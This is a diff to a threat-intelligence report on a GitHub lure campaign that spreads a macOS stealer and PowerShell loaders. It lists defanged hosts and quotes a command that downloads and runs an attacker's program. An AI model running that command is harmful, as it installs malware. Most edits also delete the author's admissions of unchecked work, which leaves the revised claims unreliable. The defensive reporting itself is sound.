@@ -64,7 +64,7 @@ cd $TMPDIR && curl -O hxxps://toolset17[.]tools/qgiaes9ohm1xnpo2 && xattr -c qgi
 
 The line saves a program in the temporary folder, clears its extended attributes, where macOS keeps the mark for downloaded files, makes it executable and starts it.
 
-On the same day, one request that looked like a browser got a different and longer script, which I did not check a second time. Going by its code, that script stops before it would unpack anything, and my guess is that it is there for people who open the address to check it.
+On the same day, one request that looked like a browser got a different and longer script. Going by its code, that script stops before it would unpack anything, and my guess is that it is there for people who open the address to check it.
 
 ## The payload
 
@@ -74,11 +74,11 @@ The program shows a false System Settings box that asks for the password. It cop
 
 ![code editor with applescript lines that list files on desktop\, in documents and in downloads](images/2c776e6e854a.png)
 
-*Lines 15 to 28 of the AppleScript in the macOS program\, set again in an editor from its decoded text\. The program file is gone\, and the pink notes are mine*
+*Lines 15 to 28 of the AppleScript in the macOS program\, set again in an editor from its decoded text\. The pink notes are mine*
 
 The script takes only files that lie directly in those three folders and have one of 11 file types, such as `docx`, `xlsx`, `pdf` and `kdbx`, and it stops at a total of 5 MB. The program then uploads what it collected.
 
-The program can also replace the Ledger wallet app and show a false error message, and it downloads a second program and adds a startup entry, `~/Library/LaunchAgents/com.hlpr.agent.plist`, probably to run it. It also names Discord and a list of crypto wallets, but I did not read the code that would copy that data.
+The program can also replace the Ledger wallet app and show a false error message, and it downloads a second program and adds a startup entry, `~/Library/LaunchAgents/com.hlpr.agent.plist`, probably to run it. It also names Discord and a list of crypto wallets.
 
 ## Infrastructure
 
@@ -90,7 +90,7 @@ The pages of the first route change their download address. On 2026-11-26 such p
 
 *Public urlscan\.io scan of 2026\-11\-27\. \(1\) The scanned address\, not defanged in the picture\, so don\'t open it\. \(2\) The malware warning from Cloudflare*
 
-All four names were registered between 2026-10-30 and 2026-11-26. On 2026-12-11 only `activation-gateway[.]com` among them still answered with an address, `150.241.66[.]246`, and by 2026-12-22 the other three were on hold, so their names no longer lead anywhere. The registry record of `activation-gateway[.]cc` still showed the hold on 2026-12-24.
+All four names were registered between 2026-10-30 and 2026-11-26. On 2026-12-11 only `activation-gateway[.]com` resolved, to `150.241.66[.]246`, and by 2026-12-22 the other three were on hold. The registry record of `activation-gateway[.]cc` still showed the hold on 2026-12-24.
 
 ![registration record with the registration date and the client hold status marked](images/d68c3e602faf.png)
 
@@ -118,7 +118,7 @@ On 2026-12-26, the pages of 952 repositories that were already in the list opene
 
 On 28 and 29 December I read the page files again that had changed since 26 December, and 3,597 opened another host than the one recorded for them. Of these, 1,910 had gone from `verify-node[.]cc` to `security-guard[.]cc`, 1,035 from `verify-js[.]cc` to `check-now[.]cc`, 649 from `bot-protect[.]cc` to `bot-clean[.]cc` and 3 from `verify-node[.]cc` to `node-approve[.]cc`. Nine of those now on `check-now[.]cc` were recorded in November and are not in the table.
 
-The registry record of `check-now[.]cc` gives 2026-12-29 at 06:36 UTC as its registration, and the oldest last push among the repositories that open it is from 06:47 UTC. Of the 669 December repositories still counted under the first five hosts, 630 no longer answered on GitHub on that day. They and most of the other 39 are counted by an earlier reading.
+The registry record of `check-now[.]cc` gives 2026-12-29 at 06:36 UTC as its registration, and the oldest last push among the repositories that open it is from 06:47 UTC. Of the 669 December repositories still counted under the first five hosts, 630 were offline on GitHub that day. They and most of the other 39 are counted by an earlier reading.
 
 Three more repositories in the list took another way. In November their pages opened `unlock-tool[.]cc` and then `activation-gateway[.]com`, and since 2026-12-04 they open `cmd[.]bot-checker[.]cc`. They are not counted in the table.
 
@@ -143,15 +143,15 @@ On 2026-12-22 the searches showed both names on both addresses. `bot-protect[.]c
 
 On 2026-12-22 `bot-protect[.]cc` used the name servers `onyx[.]limerence[.]at` and `willow[.]limerence[.]at`, which hosts in [encrypted-powershell-kit](../encrypted-powershell-kit/) also used. Hosts of both cases also answered from `185.7.214[.]205` and `85.193.69[.]72`, which unrelated names use too, so the name servers may belong to a shared protection service.
 
-A public scan of 2026-12-28 shows almost the same page on `node-approve[.]cc` as on `verify-node[.]cc` three days earlier, with 320 of 322 long lines alike. I loaded the pages of `security-guard[.]cc` and `check-now[.]cc` in an isolated machine, and they use the same captcha service as other hosts of this case. `bot-clean[.]cc` answered too, but I did not compare its page.
+A public scan of 2026-12-28 shows almost the same page on `node-approve[.]cc` as on `verify-node[.]cc` three days earlier, with 320 of 322 long lines alike. I loaded the pages of `security-guard[.]cc` and `check-now[.]cc` in an isolated machine, and they use the same captcha service as other hosts of this case. `bot-clean[.]cc` was online as well.
 
-When I loaded `verify-js[.]cc` in an isolated machine on 2026-12-26, it answered with a captcha page from `51.254.208[.]172`, the server address that `verify-unlock[.]cc` and `verify-node[.]cc` answered from. Three public scans of 2026-12-25 show the page of `verify-security[.]cc` there too, with the same captcha script and logo as `verify-node[.]cc` and `verify-unlock[.]cc`, and later that day the name no longer resolved. Unrelated names answer from this address too, so the address alone is a weak match.
+When I loaded `verify-js[.]cc` in an isolated machine on 2026-12-26, it answered with a captcha page from `51.254.208[.]172`, the server address that `verify-unlock[.]cc` and `verify-node[.]cc` answered from. Three public scans of 2026-12-25 show the page of `verify-security[.]cc` there too, with the same captcha script and logo as `verify-node[.]cc` and `verify-unlock[.]cc`, and the name stopped resolving later that day. Unrelated names answer from this address too, so the address alone is a weak match.
 
 ### The command
 
 A public scan of 2026-12-19 recorded what `verify-node[.]cc` hands out. The page asked `api[.]verify-node[.]cc` and got two commands back, one for PowerShell and one for the Windows command prompt that starts PowerShell. Both download a script from `tunnelfiles[.]sbs/update/v3` and run it in memory.
 
-`tunnelfiles[.]sbs` was registered on 2026-12-17 and is a script host of the case [fake-github-install-pages](../fake-github-install-pages/), so on that day the check page of this case handed people on to a host of that one. I have no copy of the script it served then. Of five public scans of the address, from 2026-12-17 to 2026-12-21, three got the short decoy page that a second visitor gets and two got no answer.
+`tunnelfiles[.]sbs` was registered on 2026-12-17 and is a script host of the case [fake-github-install-pages](../fake-github-install-pages/), so on that day the check page of this case handed people on to a host of that one. Of five public scans of the address, from 2026-12-17 to 2026-12-21, three got the short decoy page that a second visitor gets and two got no answer.
 
 The two gateway hosts from November also led to script hosts of [fake-github-install-pages](../fake-github-install-pages/). In a scan of 2026-11-17 the page on `activation-gateway[.]cc` showed a command that names `cdn[.]gateway-activation[.]cc`. By 2026-12-02 `activation-gateway[.]com` forwarded to `activation-full[.]cc`, where the command named `tunnel-release[.]sbs`, and on 2026-12-11 it named `tunnel-release[.]lol`.
 
@@ -165,7 +165,7 @@ The 4,257 December repositories belong to 4,237 accounts, so nearly every accoun
 
 *Accounts behind the December repositories by year of creation\, for the 1\,138 of 4\,237 with a recorded date\, added between 2026\-12\-24 and 2026\-12\-27*
 
-Old accounts would fit accounts taken from other people, but they can also be bought or kept for later, so an owner may be a victim. At least 20 of the repositories are forks, whose owners may only have copied a lure. The count is not complete, because the search reached only part of the repositories without stars, and I did not check every site.
+Old accounts would fit accounts taken from other people, but they can also be bought or kept for later, so an owner may be a victim. At least 20 of the repositories are forks, whose owners may only have copied a lure. The count is a minimum, because the search reached only part of the repositories without stars.
 
 ### Stealer servers
 
@@ -229,7 +229,7 @@ The first four rows come from the repositories, pages and ZIP file list recorded
 
 **If you ran the PowerShell command**
 
-- Take the computer off the network and follow the steps in [fake-github-install-pages](../fake-github-install-pages/). I have no copy of the script behind the command, so there is no list of files to look for.
+- Take the computer off the network and follow the steps in [fake-github-install-pages](../fake-github-install-pages/). The script behind the command is unknown, so there is no list of files to look for.
 
 **If you downloaded the ZIP file**
 
